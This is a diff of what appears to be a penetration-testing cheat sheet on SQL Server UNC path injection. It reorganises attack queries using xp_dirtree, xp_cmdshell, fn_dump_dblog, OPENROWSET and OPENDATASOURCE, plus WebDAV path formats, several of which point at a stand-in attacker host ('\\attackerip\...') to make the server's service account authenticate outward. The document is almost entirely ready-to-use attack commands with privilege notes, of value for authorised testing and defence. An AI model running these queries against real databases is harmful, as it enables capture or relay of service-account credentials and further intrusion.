@@ -192,7 +192,21 @@ xp_subdirs '\\attackerip\file'
 xp_cmdshell 'dir \\attackerip\file'
 </pre>
 
-**OpenRowSet**
+**fn_dump_dblog**
+<pre>
+-- requires sysadmin or db_owner role
+SELECT  * FROM fn_dump_dblog(NULL,NULL,'DISK',1
+,'\\attackerip\fakefile.bak'
+,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL
+,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
+,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
+,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
+,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
+,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
+,NULL,NULL,NULL,NULL)
+</pre>
+
+**OpenRowSet: Shared Account Fun**
 
 This should work on SQL Server 2005 and later.  This technique can also be used to transparently execute commands on remote SQL Servers if the servers share a service account and you are running as a sysadmin. This is just exploiting shared service accounts in another way.
 
@@ -214,57 +228,65 @@ select @sql
 EXEC sp_executeSQL @sql
 </pre>
 
---Excel 2007-2010 (unc injection)
--- requires ad-hoc queries to be enabled, but then it can be run by any login
-SELECT * --INTO #productlist
-FROM OPENROWSET('Microsoft.ACE.OLEDB.12.0',
-    'Excel 12.0 Xml;HDR=YES;Database=\\server\temp\Products.xlsx',
-    'SELECT * FROM [ProductList$]');
+**OpenRowSet: Microsoft.Jet.OLEDB.4.0**
 
---Excel 97-2003(unc injection)
--- requires ad-hoc queries to be enabled, but then it can be run by any login
-SELECT * --INTO #productlist
+Ref: https://www.experts-exchange.com/articles/3025/Retrieving-Data-From-Excel-Using-OPENROWSET.html
+
+Ref: https://msdn.microsoft.com/en-us/library/ms179856.aspx
+<pre> 
+SELECT * FROM OPENDATASOURCE('Microsoft.Jet.OLEDB.4.0',
+'Data Source=\\server1\DataFolder\Documents\TestExcel.xls;Extended Properties=EXCEL 5.0')...[Sheet1$] ; 
+</pre>
+
+<pre>
+-- Excel 97-2003
+-- Requires ad-hoc queries to be enabled and the provider to be installed.
+SELECT * 
 FROM OPENROWSET('Microsoft.Jet.OLEDB.4.0',
     'Excel 8.0;HDR=YES;Database=\\server\temp\Products.xls',
     'select * from [ProductList$]');
+</pre>
 
-Source: https://www.experts-exchange.com/articles/3025/Retrieving-Data-From-Excel-Using-OPENROWSET.html
+**OpenRowSet: Microsoft.ACE.OLEDB.12.0**
+<pre>
+-- Excel 2007-2010 
+-- Requires ad-hoc queries to be enabled and the provider to be installed.
+SELECT * 
+FROM OPENROWSET('Microsoft.ACE.OLEDB.12.0',
+    'Excel 12.0 Xml;HDR=YES;Database=\\server\temp\Products.xlsx',
+    'SELECT * FROM [ProductList$]');
+</pre>
 
+<pre>
 --old Excel with new ACE driver - working query 1 (unc injection)
 SELECT * --INTO #productlist
 FROM OPENROWSET('Microsoft.ACE.OLEDB.12.0',
     'Excel 8.0;HDR=YES;Database=\\server\temp\Products.xls',
     'SELECT * FROM [ProductList$]');
+</pre>
 
+<pre>
 --old Excel with new ACE driver - working query 2 (unc injection)
 SELECT * --INTO #productlist
 FROM OPENROWSET('Microsoft.ACE.OLEDB.12.0',
     'Excel 12.0;HDR=YES;Database=\\server\temp\Products.xls',
     'SELECT * FROM [ProductList$]');
+</pre>
 
---(unc injection)
+<pre>
 SELECT * --INTO #productlist
 FROM OPENROWSET('Microsoft.ACE.OLEDB.12.0',
     'Excel 12.0 Xml;HDR=YES;Database=\\server\temp\Products.xlsx',
     'SELECT * FROM [ProductList$]');
-    
--- requires sysadmin or db_owner role
-SELECT  * FROM fn_dump_dblog(NULL,NULL,'DISK',1
-,'\\attackerip\fakefile.bak'
-,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL
-,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
-,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
-,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
-,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
-,NULL,NULL,NULL,NULL,   NULL,NULL,NULL,NULL,NULL,NULL
-,NULL,NULL,NULL,NULL)
-    
---OpenDataSource
--- works on everything since 2k8, requires ad-hoc queries to be enabled, but then it can be run by any login
-- Ref: https://msdn.microsoft.com/en-us/library/ms179856.aspx
-SELECT * FROM OPENDATASOURCE('Microsoft.Jet.OLEDB.4.0','Data Source=\\server1\DataFolder\Documents\TestExcel.xls;Extended Properties=EXCEL 5.0')...[Sheet1$] ; 
+</pre>
+        
 
--- Web Dav Notes
-xp_dirtree '\\hostname@SSL\test' --ssl 443
+**WebDAV Notes**
+
+Below are some formats supported for WebDAV.
+<pre>
+xp_dirtree '\\hostname@SSL\test'      --ssl 443
 xp_dirtree '\\hostname@SSL@1234\test' --ssl port 1234
-xp_dirtree '\\hostname@1234\test' --http
+xp_dirtree '\\hostname@1234\test'     --http
+</pre>
+
